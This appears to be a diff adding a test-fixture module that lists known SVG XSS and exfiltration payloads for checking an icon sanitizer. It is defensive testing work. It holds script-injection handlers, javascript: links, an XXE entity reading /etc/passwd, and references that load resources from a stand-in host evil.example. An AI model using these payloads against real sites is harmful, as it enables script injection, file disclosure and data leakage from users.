@@ -1,0 +1,38 @@
+// Known SVG XSS and exfiltration payloads, shared by tests/icon-core.test.mjs (string checks) and
+// scripts/verify-icon-slots.mjs (each browser's own parser). `js` is the script a payload tries to run.
+export function svgXssPayloads(js = "alert(1)") {
+  return [
+    `<svg onload="${js}"><path d="M0 0"/></svg>`,
+    `<svg><script>${js}</script><path d="M0 0"/></svg>`,
+    `<svg><script xlink:href="data:,${js}"/></svg>`,
+    `<svg><foreignObject><iframe src="javascript:${js}"></iframe></foreignObject></svg>`,
+    `<svg><foreignObject><img src=x onerror=${js}></foreignObject></svg>`,
+    `<svg><a href="javascript:${js}"><rect width="9" height="9"/></a></svg>`,
+    `<svg><a xlink:href="javascript:${js}"><text>x</text></a></svg>`,
+    `<svg><image href="https://evil.example/track.png"/></svg>`,
+    `<svg><image xlink:href="javascript:${js}"/></svg>`,
+    `<svg><use href="https://evil.example/sprite.svg#a"/></svg>`,
+    `<svg><use xlink:href="data:image/svg+xml;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+"/></svg>`,
+    `<svg><style>@import url(https://evil.example/x.css); rect{fill:url(https://evil.example/f)}</style></svg>`,
+    `<svg><rect style="fill:url(https://evil.example/f)" width="9" height="9"/></svg>`,
+    `<svg><rect fill="url(https://evil.example/f#x)" width="9" height="9"/></svg>`,
+    `<svg><linearGradient id="a" href="https://evil.example/g.svg#b"/></svg>`,
+    `<svg><animate attributeName="href" to="javascript:${js}"/><set attributeName="onmouseover" to="${js}"/></svg>`,
+    `<svg><path d="M0 0" ONLOAD="${js}" OnClick="${js}"/></svg>`,
+    `<svg><path d="M0 0" onload&#x3D;"${js}"/></svg>`,
+    `<svg><g><g><g><script>${js}</script></g></g></g></svg>`,
+    `<!DOCTYPE svg [<!ENTITY x SYSTEM "file:///etc/passwd">]><svg><title>&x;</title></svg>`,
+    `<?xml-stylesheet href="https://evil.example/x.xsl"?><svg/>`,
+    `<svg><![CDATA[<script>${js}</script>]]></svg>`,
+    `<svg><!--<script>${js}</script>--><path d="M0 0"/></svg>`,
+    `<svg><title><script>${js}</script></title></svg>`,
+    `<svg><title>"><img src=x onerror=${js}></title></svg>`,
+    `<svg><linearGradient id="g" href="&#106;avascript:${js}"/></svg>`,
+    `<svg><path d="M0 0" fill="javascript:${js}"/></svg>`,
+    `<svg><discard onbegin="${js}"/><handler>${js}</handler></svg>`,
+    `<svg/onload=${js}>`,
+    `<svg><iframe srcdoc="<script>${js}</script>"></iframe></svg>`,
+    `<img src=x onerror=${js}>`,
+    `<svg><circle r="5" clip-path="url(&quot;https://evil.example/c#x&quot;)"/></svg>`,
+  ];
+}
